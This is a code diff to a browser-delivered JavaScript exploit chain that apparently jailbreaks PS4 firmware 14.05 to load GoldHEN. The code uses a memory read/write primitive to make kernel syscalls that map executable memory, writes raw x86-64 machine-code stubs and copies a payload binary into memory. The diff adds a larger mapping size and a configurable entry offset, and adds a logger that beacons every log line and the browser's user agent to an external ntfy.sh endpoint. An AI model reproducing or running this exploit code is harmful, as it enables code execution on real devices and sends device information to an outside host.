@@ -856,19 +856,20 @@ function run(){
                   plog("X1408S-MAP","rv=0x"+maprv.toString(16));
                   if(maprv!==P){ plog("X1408S-FAIL","map"); return; }
                   var PAY=0n;
+                  var gMapSize=(window.__GOLDBIN && window.__GOLDBIN.length>0x80000)?0x400000n:0x200000n;
                   try{
                     RW.write64(rig2.F,0n);
-                    wBuildCalls(rig2,[{num:477,args:[0n,0x200000n,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                    wBuildCalls(rig2,[{num:477,args:[0n,gMapSize,7n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
                     await rig2.rpc("fire",s2Lo,s2Hi);
                     PAY=RW.read64(rig2.F);
                     if(!(PAY>0x10000n && PAY<0x800000000000n)){
                       RW.write64(rig2.F,0n);
-                      wBuildCalls(rig2,[{num:477,args:[0n,0x200000n,3n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                      wBuildCalls(rig2,[{num:477,args:[0n,gMapSize,3n,0x1002n,-1n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
                       await rig2.rpc("fire",s2Lo,s2Hi);
                       PAY=RW.read64(rig2.F);
                       if(PAY>0x10000n && PAY<0x800000000000n){
                         RW.write64(rig2.F,0n);
-                        wBuildCalls(rig2,[{num:74,args:[PAY,0x200000n,7n,0n,0n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
+                        wBuildCalls(rig2,[{num:74,args:[PAY,gMapSize,7n,0n,0n,0n],save:rig2.F}],0n,0n,rig2.F+0x30n,0);
                         await rig2.rpc("fire",s2Lo,s2Hi);
                       } else { PAY=0n; }
                     }
@@ -1404,6 +1405,8 @@ function run(){
                                   var gbk=window.__GOLDBIN;
                                   if(gbk && gbk.length>1000 && PAY!==0n){
                                     var gEntry=(5+(gbk[1]|(gbk[2]<<8)|(gbk[3]<<16)|(gbk[4]<<24)))>>>0;
+                                    var gIsGold=(gbk[0]===0xE9);
+                                    var gEntryOff=gIsGold?0x1653n:0n;
                                     RW.setWindow(PAY);
                                     var gwo=Number(PAY-RW.base), gdv=RW.view;
                                     var gi=0; for(;gi+4<=gbk.length;gi+=4){ gdv.setUint32(gwo+gi,(gbk[gi]|(gbk[gi+1]<<8)|(gbk[gi+2]<<16)|(gbk[gi+3]<<24))>>>0,true); }
@@ -1461,7 +1464,7 @@ function run(){
                                           ;
                                           if(maxn===(newMax|0)){
                                             ;
-                                            qDoSys(74,PAY,0x200000n,7n,0n,0n);
+                                            qDoSys(74,PAY,gMapSize,7n,0n,0n);
                                             var mrv=RW.read64(SCR);
                                             ;
                                             if(mrv===0n){
@@ -1471,7 +1474,7 @@ function run(){
                                               ;
                                               RW.setWindow(PAY);
                                               var pOff=Number(PAY-RW.base);
-                                              for(var pf=0; pf<0x200000; pf+=0x1000){
+                                              for(var pf=0; pf<Number(gMapSize); pf+=0x1000){
                                                 var pv0=RW.view.getBigUint64(pOff+pf,true);
                                                 RW.view.setBigUint64(pOff+pf,pv0,true);
                                               }
@@ -1483,7 +1486,7 @@ function run(){
                                               }
                                               for(; cgi<gbk.length; cgi++) RW.view.setUint8(gpOff+cgi,gbk[cgi]);
                                               ;
-                                              var LOWP=PAY+0x1D8000n;
+                                              var LOWP=(gMapSize>0x200000n)?(PAY+0x3F0000n):(PAY+0x1D8000n);
                                               var lowOff=Number(LOWP-RW.base);
                                               var tstub=[0x48,0xb8,0x78,0x56,0x34,0x12,0x00,0x00,0x00,0x00,0x48,0xb9,0x90,0x6c,0x00,0x00,0x00,0x00,0x00,0x00,0x48,0x89,0x01,0x31,0xc0,0xc3];
                                               for(var ts=0; ts<tstub.length; ts++) RW.view.setUint8(lowOff+ts,tstub[ts]);
@@ -1543,10 +1546,12 @@ function run(){
                                                       var TF=function(off){return GP+BigInt(off);};
                                                       var put64b=function(arr,v){ for(var pi=0;pi<8;pi++) arr.push(Number((BigInt(v)>>BigInt(8*pi))&0xffn)); };
                                                       ;
-                                                      RW.setWindow(GP);
-                                                      var p3=Number(GP-RW.base);
-                                                      for(var zi=0x4fba8; zi<0x50000; zi++) RW.view.setUint8(p3+zi,0);
-                                                      RW.view.setUint16(p3+0x4fba8,0x57d,true);
+                                                      if(gIsGold){
+                                                        RW.setWindow(GP);
+                                                        var p3=Number(GP-RW.base);
+                                                        for(var zi=0x4fba8; zi<0x50000; zi++) RW.view.setUint8(p3+zi,0);
+                                                        RW.view.setUint16(p3+0x4fba8,0x57d,true);
+                                                      }
                                                       ;
                                                       var beforeGate=qReadDword(base+0x527n);
                                                       ;
@@ -1666,7 +1671,7 @@ function run(){
                                                       mb.push(0x48,0xb9); put64b(mb,S661); mb.push(0x48,0xb8); put64b(mb,w0); mb.push(0x48,0x89,0x01);
                                                       mb.push(0x48,0xb9); put64b(mb,S661+8n); mb.push(0x48,0xb8); put64b(mb,origCall); mb.push(0x48,0x89,0x01);
                                                       mb.push(0x48,0xb9); put64b(mb,S661+0x28n); mb.push(0x48,0xb8); put64b(mb,w28); mb.push(0x48,0x89,0x01);
-                                                      mb.push(0x48,0xb8); put64b(mb,TF(0x1653n));
+                                                      mb.push(0x48,0xb8); put64b(mb,TF(gEntryOff));
                                                       mb.push(0x48,0x83,0xec,0x08,0xff,0xd0,0x48,0x83,0xc4,0x08,0x48,0xba); put64b(mb,PAY+0x102000n);
                                                       mb.push(0x89,0x02,0x31,0xc0,0xc3);
                                                       RW.setWindow(PAY);
@@ -1779,6 +1784,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
     logEl.scrollTop = logEl.scrollHeight;
   }
   var sentDone = false;
+  function rlog(t){ try{ if(navigator.sendBeacon) navigator.sendBeacon("https://ntfy.sh/exlpo-log-f4219cf12df0", String(t)); }catch(e){} }
   function sendTail(reason) {
     try {
       var txt = "KEX14 " + reason + " attempt=" + (window.__kexAttempt || 1) + "\n" + lines.join("\n") + "\n";
@@ -1815,6 +1821,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
     } catch (e) {}
     var text = String(tag || "") + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
     addLine(text);
+    rlog(text);
     try { statusFor(String(tag || ""), detail); } catch (e) {}
     if (!sentDone && String(tag || "") === "X1408S-DONE") {
       sentDone = true;
@@ -1833,6 +1840,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
   addLine("MANSOOR0X  //  PS4 14.05  //  GoldHEN", "dim");
   addLine("KEX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
   addLine("MANSOOR0X  automatic start enabled", "dim");
+  rlog("BOOT attempt=" + window.__kexAttempt + " ua=" + (navigator.userAgent || ""));
 
   if (btn) {
     btn.addEventListener("click", function () {
